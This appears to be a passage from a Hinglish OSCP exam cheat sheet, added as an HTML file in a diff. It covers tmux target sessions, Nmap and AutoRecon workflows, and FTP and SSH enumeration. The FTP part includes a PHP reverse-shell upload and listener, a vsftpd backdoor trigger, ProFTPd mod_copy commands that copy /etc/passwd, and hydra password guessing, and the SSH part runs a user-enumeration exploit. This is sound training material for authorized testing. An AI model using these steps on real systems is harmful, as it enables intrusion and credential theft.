@@ -1,0 +1,2108 @@
+<blockquote><p><strong>SIRF EXAM SE PEHLE — external links:</strong> is file ke kuch external links (tmux install sources) sirf exam se pehle ki research/setup ke liye hain. Exam ke dauraan kuch fetch ya install mat karo; exam-day ki har cheez is app me offline hai.</p></blockquote>
+<details id="ref-0-table-of-contents" open>
+<summary>📋 Suchi — Enumeration</summary>
+<p><a href="#ref-0-v5-navigation-note">0. Yahan se shuru karo — ek baar me ek machine</a> · <a href="#ref-1-pre-engagement-setup">1. Engagement se pehle ki setup</a> (tmux config <a href="#ref-appendix-a-tmux">Appendix A</a> me hai) · <a href="#ref-2-reconnaissance-host-discovery">2. Host discovery</a> · <a href="#ref-3-nmap-port-scanning">3. Nmap &amp; port scanning</a> · <a href="#ref-4-service-enumeration-every-port">4. Service enumeration — har port</a> · <a href="#ref-5-vulnerability-identification">5. Vulnerability pehchanna</a> · <a href="#ref-appendix-a-tmux">Appendix A — tmux setup &amp; operator runbook</a></p>
+</details>
+<h2 id="ref-0-v5-navigation-note">0. YAHAN SE SHURU KARO — ek baar me ek machine</h2>
+<div class="refExamQuickstart">
+<h3>Kai machines ka workflow (ek baar me ek target)</h3>
+<p><strong>Ek target = ek tmux session + ek folder.</strong> Poore OSCP exam ke liye kabhi persistent/global <code>export IP</code> use mat karo. Har session ke variables set karne ke liye <code>~/bin/target.sh</code> (exam se pehle installed aur tested) use karo.</p>
+<p><strong>Launch syntax:</strong> script ko apne normal shell se seedha chalao, <code>~/bin/target.sh 192.168.132.169</code> (ya <code>target.sh 192.168.132.169</code> agar <code>~/bin</code> <code>PATH</code> par hai). <strong>Iske aage <code>tmux</code> mat lagao.</strong> Script khud har target ka tmux session banata hai aur usse attach/switch karta hai. <code>tmux target.sh 192.168.132.169</code> chalane se tmux ek tmux command chalane ki koshish karta hai jiska naam <code>target.sh</code> hai; ye shell script launch nahi karta aur jab koi server na ho to <code>no server running on /tmp/tmux-UID/default</code> de sakta hai.</p>
+<pre class="ref-code"><code class="language-bash"># EK command chalao, phir detach karo (Ctrl+A, d) ya doosra terminal use karo
+~/bin/target.sh 10.10.10.5 --lport 4444
+~/bin/target.sh 10.10.10.6 --lport 4445
+
+# Active Directory: scope ke har host ke liye alag sessions
+~/bin/target.sh DC01 --ip 10.10.10.100 --domain corp.local --dc 10.10.10.100 --lport 4446
+~/bin/target.sh WS01 --ip 10.10.10.101 --domain corp.local --dc 10.10.10.100 --lport 4447
+~/bin/target.sh WS02 --ip 10.10.10.102 --domain corp.local --dc 10.10.10.100 --lport 4448
+
+# Optional NOTES session, scan karne wali machine NAHI hai:
+~/bin/target.sh AD_set --domain corp.local --dc 10.10.10.100
+
+# Target pane me: HAR scan ya listener se pehle check karo
+printf 'TARGET=%s IP=%s LHOST=%s LPORT=%s DOMAIN=%s DC=%s\n' \
+ "$TARGET" "$IP" "$LHOST" "$LPORT" "$DOMAIN" "$DC"
+pwd
+test -n "$IP" &amp;&amp; mkdir -p scans/nmap &amp;&amp; sudo nmap -Pn -n -p- --open -oA scans/nmap/tcp-all "$IP"</code></pre>
+<p><strong>Kyun:</strong> working files <code>~/oscp/&lt;target&gt;/</code> ke andar rehti hain; <code>LHOST</code> session shuru hote waqt tumhare local <code>tun0</code> se aata hai, aur ek saath chalne wale listeners ko alag-alag <code>LPORT</code>s chahiye. <code>AD_set</code> session me jaan-bujh kar koi <code>IP</code> nahi hai. Asal assigned IPs use karo, upar wale examples nahi.</p>
+<p><strong>Session badalna:</strong> <kbd>Ctrl+A</kbd>, phir <kbd>s</kbd> (tmux session picker). Maujooda session ke liye <code>target.sh</code> dobara chalane se wo uske variables badle bina <em>dobara attach ho jata hai</em>. <code>tmux set-environment</code> sirf <em>aane wale</em> processes par asar karta hai, khule shells par nahi; target IPs ko wahi badalne se bacho.</p>
+<div class="quickLinks"><a href="#ref-1-3-tmux-setup-never-work-without-it">Exam se pehle: scripts install karo</a><a href="#ref-exam-tmux-operator-runbook">Exam ke dauraan: tmux + logs</a><a href="#ref-3-1-nmap-workflow-fast-default-adaptive-rate">Nmap workflow</a><a href="#ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">HTTP / Nikto</a></div>
+</div>
+<h2 id="ref-1-pre-engagement-setup">1. ENGAGEMENT SE PEHLE KI SETUP</h2>
+<details id="ref-1-1-environment-variables">
+<summary>⚙️ 1.1 Target variables — koi global IP nahi</summary>
+<p><b>Kai OSCP machines:</b> <b>mat</b> daalo <code>export IP=10.10.10.x</code> ko <code>~/.bashrc</code>, <code>~/.zshrc</code> ya shared terminal me. Har machine ka apna IP, evidence aur scan path hona chahiye. <a href="#ref-1-3-tmux-setup-never-work-without-it">tmux target.sh setup</a> har session ke environment variables alag define karta hai; <a href="#ref-exam-tmux-operator-runbook">Exam ke dauraan wala runbook</a> kai sessions launch karna dikhata hai.</p>
+<pre class="ref-code"><code class="language-bash"># Exam day se PEHLE pakka karo: commands aur display interfaces
+command -v tmux nmap awk sed
+tmux -V  # target.sh ko 'new-session -e' support wala tmux chahiye
+ip -4 -o addr show dev tun0  # exam VPN connect karne ke baad dobara chalao
+# Global shell startup par koi persistent/exported IP ya DOMAIN/DC nahi.</code></pre>
+<p><b>Exam ke dauraan:</b> <code>IP</code> = sirf wahi machine; <code>TARGET</code> = machine ka label; <code>DOMAIN</code> aur <code>DC</code> optional AD context hain; <code>LHOST</code> session bante waqt <code>tun0</code> se liya jata hai; <code>LPORT</code> optional hai aur ek saath listeners chalate waqt alag hona chahiye.</p>
+</details>
+<details id="ref-1-2-directory-structure">
+<summary>📁 1.2 Har machine ki directory layout (shared scan output nahi)</summary>
+<p><code>~/bin/target.sh</code> har host ke liye <code>~/oscp/</code> ke andar alag folder banata hai. Manually ek shared <code>newbox</code> mat chalao aur global <code>$IP</code> badalte mat raho.</p>
+<pre class="ref-code"><code class="language-text">~/oscp/
+├── 10.10.10.5/            # target A: session oscp_10_10_10_5
+│   ├── loot/
+│   ├── exploits/
+│   └── scans/nmap/         # Nmap workflow banata hai, tmux setup NAHI
+├── 10.10.10.6/            # target B: alag session + scan files
+│   ├── loot/
+│   ├── exploits/
+│   └── scans/nmap/         # Nmap workflow banata hai, tmux setup NAHI
+└── AD_set/                # optional alag AD notes/coordination session
+    ├── loot/
+    └── exploits/</code></pre>
+<p>Nmap <b>sahi target session ke andar se</b> chalao. Section 3.1 us session ki current directory me <code>scans/nmap</code> banata hai; <code>-oA</code> base name usi machine ke liye local hai. Output path saaf taur par badle bina machine B ko machine A ke session se kabhi scan mat karo.</p>
+</details>
+<p><strong>1.3 tmux setup — is file ke aakhir me <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> me le jaya gaya hai.</strong> Install aur test <em>exam day se pehle</em> karo (<code>bash tmux/install.sh</code>, phir <code>bash tmux/install.sh --check</code>); exam ke dauraan tmux config install ya dobara mat likho. Poora Night Ops theme, clipboard setup, script sources aur troubleshooting appendix me hai — kuch delete nahi hua.</p>
+<details id="ref-1-4-wordlists-every-important-path">
+<summary>📚 1.4 Wordlists --- Har Zaroori Path</summary>
+<pre class="ref-code"><code class="language-bash"># Passwords
+/usr/share/wordlists/rockyou.txt   # rockyou.txt.gz ho sakta hai — pehle decompress karo: sudo gzip -dk /usr/share/wordlists/rockyou.txt.gz
+/usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt
+/usr/share/seclists/Passwords/Leaked-Databases/rockyou-75.txt
+
+# Web content dhoondhna
+/usr/share/seclists/Discovery/Web-Content/common.txt
+/usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
+/usr/share/seclists/Discovery/Web-Content/directory-list-2.3-big.txt
+/usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt
+/usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt  # Parameter fuzzing
+
+# DNS
+/usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+/usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt
+
+# Usernames
+/usr/share/seclists/Usernames/xato-net-10-million-usernames.txt
+/usr/share/seclists/Usernames/Names/names.txt
+
+# SNMP
+/usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt
+
+# Default-credential shortlist ka source — pehle policy/rate-limit review; ek host par ek sahi wajah wala pair behtar hai.
+/usr/share/seclists/Passwords/Default-Credentials/default-passwords.csv
+</code></pre>
+</details>
+<details id="ref-1-5-tool-verification-confirm-these-are-installed">
+<summary>🛠️ 1.5 Tool Verification --- Pakka Karo Ye Installed Hain</summary>
+<pre class="ref-code"><code class="language-bash"># Core commands — exam day se PEHLE pakka karo:
+command -v nmap autorecon gobuster feroxbuster ffuf nikto whatweb wpscan
+command -v hydra hashcat john nxc netexec impacket-psexec evil-winrm
+command -v bloodhound-ce-python rusthound-ce bloodhound-start sharphound responder   # responder: sirf installed hai ye pakka karo — poisoning/spoofing mana hai; sirf passive -A (03 §8.2 dekho)
+command -v chisel socat msfconsole searchsploit smbclient ldapsearch snmpwalk
+command -v certipy burpsuite
+command -v git git-dumper
+command -v impacket-dacledit impacket-owneredit impacket-GetLAPSPassword impacket-GetADComputers
+# Optional — sirf agar tum inhe use karte ho (stock Kali me NAHI hain; na hona exam nahi rokta):
+#   pipx install bloodyAD        # sirf tab jab tum asal me bloodyAD use karte ho
+#   impacket-badsuccessor standard Kali/Impacket binary ka naam nahi hai — iske peeche mat pado;
+#   iske bajaye AD file ke BadSuccessor steps use karo.
+
+# Version / local madad:
+nxc --version 2&gt;/dev/null
+certipy -v 2&gt;/dev/null
+impacket-psexec -h 2&gt;/dev/null | head
+bloodhound-ce-python -h 2&gt;/dev/null | head
+rusthound-ce -h 2&gt;/dev/null | head
+
+# EXAM RULES YAAD RAKHO:
+# - Burp Community/Free allowed example hai; Burp Pro/commercial offensive services mana hain.
+# - SQLmap: OSCP+ par MANA hai; yahan koi SQLmap workflow shamil nahi hai.
+# - Responder poisoning/spoofing: MANA action hai.
+# - Metasploit restricted functionality: EK chuna hua target.
+
+# Exam se turant pehle surprise pip upgrades ke bajaye Kali packages behtar hain:
+# sudo apt install netexec python3-impacket bloodhound bloodhound-ce-python certipy-ad
+</code></pre>
+</details>
+<details id="ref-1-6-pre-exam-checklist">
+<summary>🔥 1.6 Exam Se Pehle Ki Checklist</summary>
+<pre class="ref-code"><code>[ ] VPN connected — verify with: ping -c1 &lt;first-target-IP-from-the-control-panel&gt; (from inside that target's session — $IP is empty outside it)
+[ ] tun0 interface up hai — ip a show tun0
+[ ] Burp Suite chal raha hai, proxy configured hai
+[ ] /etc/hosts ready to add entries
+[ ] Note-taking app khula hai (Obsidian/CherryTree)
+[ ] tmux per-pane logging verified hai (log ka content check karo, sirf filenames nahi)
+[ ] Exam control panel khula hai
+[ ] Screenshots folder taiyaar hai
+[ ] Pakke kaam karne wale shells: nc listener test, msfvenom test payload
+[ ] Clock shuru — exam khatm hone ka samay note karo
+[ ] ProtonVPN/koi aur VPN DISCONNECTED hai (sirf exam VPN use karo)
+[ ] Phone/tablet/doosre electronic devices hata diye ya door rakh diye; koi extra unshared monitor/TV nahi
+[ ] Paani, snacks taiyaar hain
+</code></pre>
+</details>
+<hr/>
+<hr/>
+<p><strong>Exam ke dauraan wala tmux operator runbook — is file ke aakhir me <a href="#ref-appendix-a-tmux">Appendix A (tmux setup &amp; operator runbook)</a> me le jaya gaya hai.</strong> Pehle se tested <code>target.sh</code> aur tmux bindings use karo; exam ke dauraan tmux/plugins dobara install ya scripts dobara mat likho. Kuch delete nahi hua.</p>
+<h2 id="ref-2-reconnaissance-host-discovery">2. RECONNAISSANCE &amp; HOST DISCOVERY</h2>
+<details id="ref-2-1-network-sweep-find-live-hosts">
+<summary>🌐 2.1 Network Sweep --- Live Hosts Dhoondho</summary>
+<pre class="ref-code"><code class="language-bash"># Scope ek baar define karo, Exam Control Panel se (sirf exact in-scope CIDR):
+SCOPE_CIDR=10.10.10.0/24   # apni exam range se badlo — hardcoded example range kabhi sweep mat karo
+
+# Ping sweep
+nmap -sn "$SCOPE_CIDR" -oN scans/nmap/hosts.txt
+
+# ARP discovery tun0 paar NAHI karti (layer-3 VPN tunnel me ARP hota hi nahi) — yahan
+# netdiscover / arp-scan mat use karo: ye kuch nahi dete, ya tumhare apne LAN ke hosts dete hain.
+# Exam VPN par host discovery sirf nmap -sn aur fping hai (upar).
+
+# fping
+fping -a -g "$SCOPE_CIDR" 2&gt;/dev/null
+
+# Range discovery sirf tab jab Exam Control Panel ka scope/routing use saaf taur par sahi thahraye.
+# Dheere shuru karo; interesting results Nmap se pakke karo.
+masscan -p0-65535 $SCOPE_CIDR --rate=1000 -oX scans/nmap/masscan.xml   # $SCOPE_CIDR §2.1 ke upar define hai
+grep -o 'portid="[0-9]*"' scans/nmap/masscan.xml | grep -o '[0-9]*' | sort -un | paste -sd, -   # §3.1 jaisi $ports list me parse karo — bina parse kiya masscan output bharosemand port list nahi hai
+# masscan output dobara parse karna hi hoga — akele me ye bharosemand port list nahi hai.
+</code></pre>
+</details>
+<details id="ref-2-2-etc-hosts-management">
+<summary>📝 2.2 /etc/hosts Management</summary>
+<pre class="ref-code"><code class="language-bash"># Target ko hosts me jodo
+grep -q "$IP" /etc/hosts || echo "$IP domain.local dc01.domain.local" | sudo tee -a /etc/hosts   # /etc/hosts ko root chahiye; guard dobara chalane par duplicate lines rokta hai
+
+# Tip: Hamesha check karo web app ko hostname chahiye ya IP
+# Kuch apps sirf hostname par jawab dete hain (virtual hosting)
+curl -H "Host: $DOMAIN" http://$IP/   # $DOMAIN cert/banner se (§4.5) — hardcoded domain.local kabhi fuzz mat karo
+
+# Vhost dhoondhna
+gobuster vhost -u http://$IP --domain "$DOMAIN" -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --append-domain
+ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://$IP -H "Host: FUZZ.$DOMAIN" -fs 0
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-3-nmap-port-scanning">3. NMAP &amp; PORT SCANNING</h2>
+<details id="ref-3-1-nmap-workflow-fast-default-adaptive-rate">
+<summary>🔍 3.1 Nmap Workflow — Bharosemand Do-Pass Baseline</summary>
+<p><code>[SCAN:RELIABLE] [OUTPUT:TRIAGE]</code></p>
+<blockquote>
+<p><strong>Exam default:</strong> pehle open ports dhoondho, phir sirf unhi ports ko fingerprint karo. Agar port map shaq wali had tak khaali lage, to us host par noisy enumeration roko aur service ke na hone ka andaza lagane se pehle ek saaf discovery pass dobara karo.</p>
+</blockquote>
+<pre class="ref-code"><code class="language-bash"># STEP 0: Output directory ek baar banao
+mkdir -p scans/nmap
+
+# STEP 1: SAAF FULL-TCP DISCOVERY — abhi -sC/-sV nahi
+sudo nmap -Pn -n -p- --open -T4 --max-retries 2 -oA scans/nmap/tcp-all "$IP"
+
+ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-all.nmap | paste -sd, -)
+echo "Open TCP: $ports"
+
+# STEP 1B: SANITY RECOVERY — sirf agar results kam/ajeeb lagein
+# Validate karte samay ISI host ke khilaf ferox/gobuster/doosra noisy kaam roko.
+# sudo nmap -Pn -n -p- --open -T3 --max-retries 3 -oA scans/nmap/tcp-verify "$IP"
+# verify_ports=$(awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-verify.nmap | paste -sd, -)
+# echo "Verify TCP: $verify_ports"
+# ports="$verify_ports"   # STEP 2 me validated list asal me USE karne ke liye uncomment karo — warna STEP 2 ab bhi original shak wali list ka fingerprint karega
+# Agar lists khaasa alag hon: --reason, packet loss, VPN/pivot raasta aur ek jaani hui service dekho.
+
+# STEP 2: TARGETED VERSION + DEFAULT-SCRIPT FINGERPRINT (-sC -sV) — sirf pakke open ports
+# Is app ka standard detail pass (09 §20.2 jaisa): -sC = default NSE scripts, -sV = version detection.
+test -z "$ports" &amp;&amp; echo "NO OPEN PORTS EXTRACTED — re-check scans/nmap/tcp-all.nmap; do NOT run STEP 2 until $ports is non-empty"   # yahan kabhi "exit 1" nahi: interactive pane me paste karne par ye tumhara shell maar deta hai
+test -n "$ports" &amp;&amp; sudo nmap -Pn -n -sC -sV -p "$ports" -oA scans/nmap/tcp-detail "$IP"
+
+# OPTIONAL TEZI — sirf jab raasta lagatar sahi behave kare
+# sudo nmap -Pn -n -p- --open --min-rate 1000 --max-retries 2 -oA scans/nmap/tcp-fast "$IP"
+
+# STEP 3: PEHLE TARGETED UDP (default) — zyada value wale UDP ports; tez aur evidence par based
+sudo nmap -Pn -n -sU --open -p 53,69,111,123,137,161,500,1194 --max-retries 2 -oA scans/nmap/udp-targeted "$IP"
+# --open noise hata deta hai; bachi open|filtered rows ko service-specific probe chahiye, version scan nahi.
+# 53 DNS, 69 TFTP, 111 RPC, 123 NTP, 137 NetBIOS, 161 SNMP, 500 ISAKMP, 1194 OpenVPN.
+# Doosre UDP sirf wajah ho tab dekhne layak hain: 138,162,514 (syslog).
+# TIME-BOXED top-100 UDP (optional, dheema): UDP top-100 me 30+ minute lag sakte hain — use
+# background me / ek samay par ek host par chalao aur sirf tab jab targeted pass use sahi thahraye:
+# sudo nmap -Pn -n -sU --top-ports 100 --max-retries 2 -oA scans/nmap/udp-top100 "$IP"
+
+# STEP 4: Pakke open TCP ports par DEFAULT NSE — STEP 2 ke -sC me pehle hi ho gaya;
+# alag se sirf tab chalao jab STEP 2 chhoda gaya ho ya taaza NSE-only pass chahiye.
+# -sC = --script=default. Exam se pehle default scripts review karo:
+# nmap --script-help default
+# Kuch default scripts intrusive hain: sirf authorized in-scope hosts par chalao.
+# test -n "$ports" &amp;&amp; sudo nmap -Pn -n --script=default -p "$ports" -oA scans/nmap/nse-default "$IP"   # SIRF agar STEP 2 chhoda gaya ho — STEP 2 (-sC) pehle hi --script=default chala chuka hai
+
+# OPTIONAL: targeted scripts agar service evidence unhe sahi thahraye.
+# Pehle chalao: nmap --script-help smb-enum-shares
+# Phir: sudo nmap -Pn -n -p 445 --script smb-enum-shares -oA scans/nmap/nse-smb-shares "$IP"
+
+# STEP 5: OS detection sirf tab jab isse agla faisla badle
+# OS detection ko kam se kam ek open AUR ek closed port chahiye; -Pn aur sirf-open
+# port list ke saath ye aksar error deta hai ("requires at least one open and one closed port").
+# Sirf tab chalao jab discovery me ≥1 open port mila ho AUR reference ke liye jaana hua closed port ho; warna OS detection chhod do — akele $ports closed port ka saboot nahi hai. --osscan-guess output ko ishara maano, sach nahi.
+test -n "$ports" &amp;&amp; sudo nmap -Pn -n -O --osscan-guess -oA scans/nmap/os "$IP"
+</code></pre>
+<p><strong>HTTP(S) mila?</strong> <a href="#ref-4-5-http-https-ports-80-443-8080-8443-8000-8888">4.5 HTTP / HTTPS</a> kholo: har web URL (scheme, port aur hostname) pakka karo, <strong>Nikto</strong> chalao, phir content discovery aur manual verification se aage badho. Nikto ko non-web ports par mat chalao.</p>
+<h3>Scan jaanch ki seedhi</h3>
+<pre class="ref-code"><code class="language-text">PORT MAP GALAT LAG RAHA HAI?
+  ↓
+Isi host ke khilaf saath-saath chalti noisy enumeration roko
+  ↓
+Ek jaani hui service ke saath route/VPN/pivot prove karo
+  ↓
+Shaant timing par saaf -p- discovery dobara karo
+  ↓
+Sirf pakke open ports ka fingerprint karo
+  ↓
+SOCKS ke through? TCP connect (-sT) aur chhote jaane hue port sets use karo
+  ↓
+Phir bhi inconsistent? Use network/pivot problem record karo, "no service" nahi
+</code></pre>
+<p>Ye reliability ki chaal hai, ye daawa nahi ki ek timing profile har jagah sabse best hai. Tumhara maujooda VPN/pivot aur dekha gaya packet loss hi rate tay karta hai.</p>
+</details>
+<details id="ref-3-2-nmap-tips-tricks">
+<summary>⚡ 3.2 Nmap Tips &amp; Tricks</summary>
+<pre class="ref-code"><code class="language-bash"># Optional tezi, stable discovery baseline ke BAAD
+--min-rate 1000 --max-retries 2
+# Agar results adhoore lagein to rate floor hatao aur shaant tareeke se dobara try karo.
+
+# Agar firewall packets gira raha hai — ye use karo
+sudo nmap -sS -p"$ports" $IP              # SYN scan (root chahiye)
+sudo nmap -sA -p"$ports" $IP              # ACK scan (firewall rules)
+sudo nmap -sN -p"$ports" $IP              # NULL scan — sirf Unix, Windows par chhod do
+sudo nmap -sF -p"$ports" $IP              # FIN scan — sirf Unix, Windows par chhod do
+# -sN/-sF sirf Unix-jaise stacks par open/filtered alag karte hain; Windows targets par inhe chhod do (Windows har probe ko RST karta hai).
+
+# Agar host "down" lage lekin tum jaante ho wo up hai
+nmap -Pn $IP                       # Host discovery chhod do
+nmap -Pn --disable-arp-ping $IP
+
+# Proxychains ke through scan (pivoting ke liye)
+proxychains nmap -sT -Pn -p 80,443,445,22,3389 192.168.x.x
+
+# Saare formats ek saath output karo
+nmap -sC -sV -p"$ports" $IP -oA scans/nmap/tcp-detail   # §3.1 STEP 2 wala filename dobara use hota hai — use tcp-all (STEP 1 discovery) se confuse mat karo
+
+# Result se sirf open port numbers nikalo
+awk -F/ '/^[0-9]+\/tcp[[:space:]]+open/{print $1}' scans/nmap/tcp-detail.nmap   # §3.1 wala hi awk — grep "open" open|filtered aur banner text se bhi match karta hai
+
+# Nmap XML python se parse karo (automation)
+python3 -c "
+import xml.etree.ElementTree as ET
+tree = ET.parse('scans/nmap/tcp-detail.xml')
+for port in tree.findall('.//port[@protocol=\"tcp\"]'):
+    state = port.find('state').get('state')
+    if state == 'open':
+        print(port.get('portid'), port.find('service').get('name',''), port.find('service').get('product',''))
+"
+</code></pre>
+</details>
+<details id="ref-3-3-autorecon-background-assistant-manual-enumeration-still-primary">
+<summary>🚀 3.3 AutoRecon — Background Assistant, Manual Enumeration Hi Asal Hai</summary>
+<pre class="ref-code"><code class="language-bash"># Basic
+# TRADE-OFF: AutoRecon apne full-TCP + top-UDP + per-service scans chalata hai — ye
+# §3.1 manual pass ko DUPLICATE karta hai. Low-priority hosts par manual full-TCP pass ke BAJAYE ise chalao,
+# ya sirf manual pass ke baad; jab outputs alag hon to §3.1 ka tcp-all.nmap hi sahi maano.
+sudo autorecon $IP
+
+# Kai targets
+sudo autorecon 10.10.10.1 10.10.10.2 10.10.10.3
+
+# Options ke saath
+sudo autorecon $IP --single-target --output ~/oscp/$IP/   # AutoRecon iske andar results/$IP/ banata hai — §1.2 ka scans/ layout manual §3.1 pass ke liye hai
+
+# Autorecon output ka structure:
+# results/$IP/
+# ├── scans/
+# │   ├── _quick_tcp_nmap.txt
+# │   ├── _full_tcp_nmap.txt
+# │   ├── _top_20_udp_nmap.txt
+# │   ├── tcp80/            ← web enum agar port 80 mile
+# │   ├── tcp445/           ← smb enum agar port 445 mile
+# │   └── ...
+# └── report/
+
+# TIP: Jab AutoRecon chale, sabse zyada signal wali services haath se enumerate karo.
+# Automated output ko Nmap/service output padhne ka badal MAT banne do.
+# Haal ke 2026 exam feedback me baar-baar tool output me seedhe pade chhoote hue clues ka zikr hai.
+# Saath-saath kaam karo, lekin har target ke liye ek chhoti findings table rakho.
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-4-service-enumeration-every-port">4. SERVICE ENUMERATION --- HAR PORT</h2>
+<details id="ref-4-1-ftp-port-21">
+<summary>📁 4.1 FTP --- Port 21</summary>
+<p><code>[PORT:21] [SERVICE:FTP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+banner=$(nc -nv $IP 21 2&gt;&amp;1 | head -1)
+echo $banner                     # Version note karo!
+searchsploit $(echo $banner | awk '{print $1,$2}')
+
+# ── ANONYMOUS LOGIN ──
+mkdir -p loot/ftp
+ftp $IP
+# user: anonymous  pass: (khaali) ya anonymous@domain.com ya Enter dabao
+ftp&gt; binary              # Binary mode PEHLE, kisi bhi ls/get/put se pehle — text-mode transfer binaries ko chup-chaap bigaad deta hai
+ftp&gt; ls -la              # Chhupi files dikhao
+ftp&gt; pwd                 # Remote working directory pakki karo
+ftp&gt; passive             # Agar LIST ya data transfers atkein/fail hon to passive/active mode badlo
+ftp&gt; ls -la              # Mode badalne ke baad listing dobara try karo
+ftp&gt; get NECESSARY_FILE loot/ftp/TARGET-NECESSARY_FILE  # Sirf exact sahi wajah wala artifact nikalo; alag local naam chuno
+ftp&gt; put shell.php       # Sirf tab upload karo jab writable ho aur attack path se sahi thahre
+# Agar LIST fail ho lekin login kaam kare: passive mode badlo, LIST dobara try karo, phir client status dekho.
+# Agar transfer bigda ho: binary mode pakka karo aur alag local jagah par dobara try karo.
+# Default me mget/mirror mat use karo; pehle list karo aur sirf zaroori cheez nikalo.
+
+# ── FTP UPLOAD → WEB PAR CHALNE WALA PHP (YE RAASTA CHECK KARO) ──
+# Agar FTP directory web-accessible directory ke andar / usse mapped hai:
+# 1) Matching web URL/path pakka karo (jaise FTP uploads web root me girte hain).
+# 2) Pakka karo us directory ke liye PHP enabled hai; akele uploaded .php file
+#    ye saboot nahi hai ki wo execute hogi.
+# 3) Authorized lab me, apni Kali tun0 IP ($LHOST) aur listener port
+#    ($LPORT, jaise 4444) ke saath configured PHP reverse shell upload karo:
+#       ftp> put php-reverse-shell.php
+# 4) Kali par: nc -lvnp $LPORT   # step 3 wala hi port
+# 5) Use trigger karne ke liye http://$IP/<web-path>/php-reverse-shell.php par browse karo.
+# Agar connect na ho to URL-to-filesystem mapping, PHP handling,
+# upload permissions, callback IP/port aur network reachability dobara check karo.
+
+# ── JALDI HAATH SE DEFAULT-CREDENTIAL CHECK ──
+# Jab anonymous access na mile to admin:admin bhi haath se try karo.
+# FTP prompt par: Name: admin  |  Password: admin
+# Example: ftp $IP  →  admin  →  admin
+
+# ── PEHLE LIST KARO; SHARE BULK-MIRROR MAT KARO ──
+# Maujooda OSCP+ guidance exam files/source local download karne se rokti hai, jab tak
+# machine compromise karne ke liye zaroori na ho. Pehle naam enumerate karo, phir sirf
+# exact sahi wajah wala artifact nikalo aur objective ke baad local copy delete kar do.
+curl --user 'anonymous:' --list-only "ftp://$IP/"
+# Example sirf jab zaroori ho:
+# curl --user 'anonymous:' "ftp://$IP/path/NECESSARY_FILE" -o loot/NECESSARY_FILE
+
+# ── ONLINE GUESSING — AAKHRI RAASTA ──
+# Scope + lockout policy pakki karo; sirf chhoti, evidence se bani shortlist use karo.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -L users.txt -P "$SHORTLIST" $IP ftp -t 2 -V
+test -s "$SHORTLIST" &amp;&amp; medusa -h $IP -U users.txt -P "$SHORTLIST" -M ftp -t 2
+
+# ── NMAP SCRIPTS ──
+nmap -Pn -n --script ftp-anon,ftp-syst -p21 $IP
+
+# ── JAANI HUI VULNERABILITIES ──
+# vsftpd 2.3.4 → BACKDOOR → username me :) ke baad port 6200 par connect hota hai
+nmap --script ftp-vsftpd-backdoor $IP
+# Haath se trigger karo:
+echo -e "USER user:)\nPASS pass" | nc $IP 21
+nc -w 5 $IP 6200   # 5s timeout — agar prompt na aaye to backdoor trigger nahi hua; aage badho
+
+# ProFTPd mod_copy → bina login file copy (CVE-2015-3306)
+# ProFTPD 1.3.5, mod_copy; 1.3.5a / 1.3.6rc1 me fix; 18 May 2015 ko published; CVSS 10.0; CISA KEV 8 Oct 2026.
+# Pakka karo: SITE CPFR/CPTO login se PEHLE kaam karna chahiye — agar server pehle login maange to mod_copy is tareeke se exposed nahi hai.
+nc $IP 21
+SITE CPFR /etc/passwd
+SITE CPTO /var/www/html/passwd.txt
+# Phir curl http://$IP/passwd.txt
+
+# ── TIPS ──
+# Hamesha check karo:
+#   - config files (.conf, .ini, .cfg)
+#   - .bash_history
+#   - backup files (.bak, .old, .zip)
+#   - Database dumps (.sql)
+#   - SSH keys (id_rsa, authorized_keys)
+</code></pre>
+</details>
+<details id="ref-4-2-ssh-port-22">
+<summary>🔐 4.2 SSH --- Port 22</summary>
+<p><code>[PORT:22] [SERVICE:SSH]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+ssh -V   # local CLIENT version hai, target ka nahi — neeche banner / nmap -sV se shuru karo
+nc -nv $IP 22 2&gt;&amp;1 | head -1     # Banner = version
+nmap -sV -p22 $IP                 # Version bhi dikhata hai
+
+# ── ALGORITHM ENUMERATION ──
+nmap --script ssh2-enum-algos -p22 $IP
+ssh -o "KexAlgorithms=+diffie-hellman-group1-sha1" user@$IP  # Purane algos
+# Agar "no matching key exchange" error aaye:
+ssh -oKexAlgorithms=+diffie-hellman-group14-sha1 user@$IP
+# Agar failure "no matching host key type found" hai (purani ssh-rsa host key), to HOST KEY layer theek karo, KEX nahi:
+ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedAlgorithms=+ssh-rsa user@$IP   # sirf banner se purana OpenSSH pakka hone ke baad
+
+# ── USER ENUMERATION (CVE-2018-15473) ──
+# PoC pehle apni working dir me copy karo (read-only Exploit-DB tree se mat chalao):
+searchsploit -m 45233   # 45233.py yahan copy karta hai; hai ya nahi isse check karo: ls 45233.py
+python3 ./45233.py $IP 22 root   # CVE-2018-15473 — sirf OpenSSH &lt; 7.7; 15 Aug 2018 ko disclosed, CVSS 5.3, 7.7 me fix
+# Ya:
+# MSF EK-TARGET LOCK — sirf ye target chunne ke baad: use auxiliary/scanner/ssh/ssh_enumusers
+
+# ── PRIVATE KEY KA USE ──
+chmod 600 id_rsa
+ssh -i id_rsa user@$IP
+ssh -i id_rsa user@$IP -p 2222   # Custom port
+
+# ── TMUX / TERMINAL COMPATIBILITY ──
+# Agar SSH tmux ke bahar kaam kare lekin andar "Terminal initialization failure" se fail ho:
+# Compatible terminal type force karo aur TTY allocate karo:
+TERM=xterm-256color ssh -tt -i id_rsa user@$IP
+# Custom port ke liye:
